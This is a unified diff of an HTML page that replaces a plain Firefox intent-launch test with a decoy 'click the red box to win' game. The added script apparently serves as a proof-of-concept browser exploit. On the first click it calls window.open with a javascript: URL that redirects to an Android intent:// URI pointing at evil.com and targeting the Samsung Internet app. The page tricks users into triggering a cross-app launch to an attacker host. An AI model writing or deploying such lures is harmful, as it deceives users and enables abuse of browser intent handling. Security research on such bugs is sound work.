@@ -1,99 +1,53 @@
-
 <!DOCTYPE html>
-<html lang="en">
+<html>
 <head>
-  <meta charset="UTF-8">
-  <meta name="viewport" content="width=device-width, initial-scale=1.0">
-
-  <title>Firefox Intent Launch Test</title>
-
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
   <style>
-    * {
-      box-sizing: border-box;
-    }
-
     body {
       margin: 0;
-      min-height: 100vh;
-      background: #111318;
-      color: white;
-      font-family: Arial, sans-serif;
-      display: flex;
-      align-items: center;
-      justify-content: center;
-      text-align: center;
+      height: 100vh;
+      overflow: hidden;
+      user-select: none;
     }
 
-    #game {
-      padding: 24px;
-      max-width: 420px;
-      width: 100%;
-    }
-
-    #counter {
-      font-size: 28px;
-      margin-bottom: 24px;
-    }
-
-    #launchButton {
-      width: 100%;
-      padding: 18px;
-      background: #e53935;
-      color: white;
-      border: none;
-      border-radius: 10px;
-      font-size: 18px;
-      font-weight: bold;
+    #redBox {
+      position: absolute;
+      top: 10px;
+      right: 50px;
+      width: 30px;
+      height: 30px;
+      background-color: red;
       cursor: pointer;
     }
 
-    #launchButton:active {
-      transform: scale(0.98);
-    }
-
-    #status {
-      margin-top: 20px;
-      color: #aaa;
-      font-size: 14px;
-      overflow-wrap: anywhere;
+    #counter, #first {
+      position: absolute;
+      top: 50%;
+      left: 50%;
+      transform: translate(-50%, -50%);
+      font-size: 40px;
     }
   </style>
-</head>
+  <script>
 
+    var clickCount = 0;
+
+function handleClick() {
+  clickCount++;
+  document.getElementById("counter").innerHTML = "x" + clickCount;
+
+  if (clickCount == 1) {
+    
+window.open("javascript:location='intent://evil.com#Intent;scheme=https;package=com.sec.android.app.sbrowser;end'");
+
+  }
+}
+  </script>
+</head>
 <body>
   <div id="game">
-    <div id="counter">Click 3 times to test Firefox launch</div>
-
-    <button id="launchButton" type="button">
-      Click Test Button
-    </button>
-
-    <div id="status">
-      Target browser: Firefox for Android
-    </div>
+    <a id="redBox" href="#" onclick="handleClick()"></a>
+    <div id="counter">Click 3x the Red Button to win!</div>
   </div>
-
-  <script>
-    let clickCount = 0;
-
-    const counter = document.getElementById("counter");
-    const status = document.getElementById("status");
-    const button = document.getElementById("launchButton");
-
-    function handleClick() {
-      clickCount++;
-
-      counter.textContent = "Click count: " + clickCount;
-
-      if (clickCount === 1) {
-        status.textContent = "Opening Firefox...";
-
-        window.location.href =
-          "intent://example.com/#Intent;scheme=https;package=org.mozilla.firefox;end";
-      }
-    }
-
-    button.addEventListener("click", handleClick);
-  </script>
 </body>
 </html>
